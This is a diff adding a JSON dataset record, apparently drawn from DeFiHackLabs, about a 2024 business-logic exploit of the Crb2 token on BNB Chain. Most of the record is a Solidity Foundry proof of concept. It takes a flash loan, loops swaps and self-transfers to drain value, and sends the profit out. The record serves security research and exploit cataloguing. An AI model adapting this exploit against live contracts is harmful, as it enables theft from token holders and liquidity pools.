@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240616_crb2",
+  "slug": "crb2_businesslogicfl",
+  "vuln_type": "business logic flaw",
+  "protocol_name": "Crb2",
+  "attack_date": "2024-06-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Crb2 - business logic flaw - Lost: ~15K - Lost: ~15K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 15k\n// Attacker : https://bscscan.com/address/0x65bba34c11add305cb2a1f8a68cecbd6e75089cd\n// Attack Contract : https://bscscan.com/address/0x73ceea4C6571DbCf9BCc9eA77b1D8107b1D46280\n// Vulnerable Contract : https://bscscan.com/address/0xee6De822159765daf0Fd72d71529d7ab026ec2f2\n// Attack Tx : https://bscscan.com/tx/0xde59f5bd65e8f48e5b6137a3b4251afbb9b6240d1036fa6f030e21ab6d950aac\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xee6De822159765daf0Fd72d71529d7ab026ec2f2#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\npragma solidity ^0.8.0;\n\ncontract crb2 is Test {\n    uint256 blocknumToForkFrom = 39_651_175;\n    address user = 0x65bBA34C11aDd305cB2A1f8A68ceCbd6E75089Cd;\n    IERC20 crb_token;\n    IERC20 busd;\n    address pair;\n    Uni_Pair_V3 flashLoan;\n    IRouter router;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        vm.deal(user, 0.2 ether);\n\n        router = IRouter(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n        crb_token = IERC20(0xee6De822159765daf0Fd72d71529d7ab026ec2f2);\n        busd = IERC20(0x55d398326f99059fF775485246999027B3197955);\n        pair = 0x03b051dF794b36E1767cD083fFfDEbbF573eCDA6;\n        flashLoan = Uni_Pair_V3(0x46Cf1cF8c69595804ba91dFdd8d6b960c9B0a7C4);\n\n        busd.approve(address(router), type(uint256).max);\n\n        crb_token.approve(address(router), type(uint256).max);\n    }\n\n    function testExploit() public {\n        vm.startPrank(user, user);\n        busd.approve(address(router), type(uint256).max);\n        busd.approve(address(this), type(uint256).max);\n        crb_token.approve(address(this), type(uint256).max);\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"busd\", busd.balanceOf(address(user)), 18);\n\n        flashLoan.flash(address(this), 50_000 * 1e18, 0, new bytes(1));\n        emit log_named_decimal_uint(\"busd\", busd.balanceOf(address(user)), 18);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) public {\n        address[] memory buyPath = new address[](2);\n        buyPath[0] = address(busd);\n        buyPath[1] = address(crb_token);\n\n        address[] memory sellPath = new address[](2);\n        sellPath[0] = address(crb_token);\n        sellPath[1] = address(busd);\n\n        for (uint256 index = 0; index < 70; index++) {\n            router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                busd.balanceOf(address(pair)) / 10, 0, buyPath, address(this), block.timestamp\n            );\n            router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                crb_token.balanceOf(address(this)), 0, sellPath, address(this), block.timestamp\n            );\n        }\n        busd.transfer(address(crb_token), 2000 * 1e18);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            6_635_861_088_657_488_493_824, 0, buyPath, address(user), block.timestamp\n        );\n\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(1e18, 0, buyPath, address(this), block.timestamp);\n        uint256 amount = crb_token.balanceOf(address(this)) / 10_000;\n        for (uint256 index = 0; index < 100; index++) {\n            crb_token.transfer(address(crb_token), amount);\n        }\n        busd.transfer(address(crb_token), 2000 * 1e18);\n        for (uint256 index = 0; index < 250; index++) {\n            crb_token.transfer(address(crb_token), amount);\n        }\n        crb_token.transferFrom(user, address(this), crb_token.balanceOf(address(user)) / 2);\n        crb_token.transfer(address(crb_token), crb_token.balanceOf(address(this)) - amount * 10_000);\n        busd.transferFrom(user, address(this), busd.balanceOf(address(user)));\n\n        for (uint256 index = 0; index < 3000; index++) {\n            crb_token.transfer(address(crb_token), amount);\n        }\n\n        busd.transfer(address(flashLoan), 50_025 * 1e18);\n        busd.transfer(user, busd.balanceOf(address(this)));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-06/Crb2_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~15K"
+  }
+}
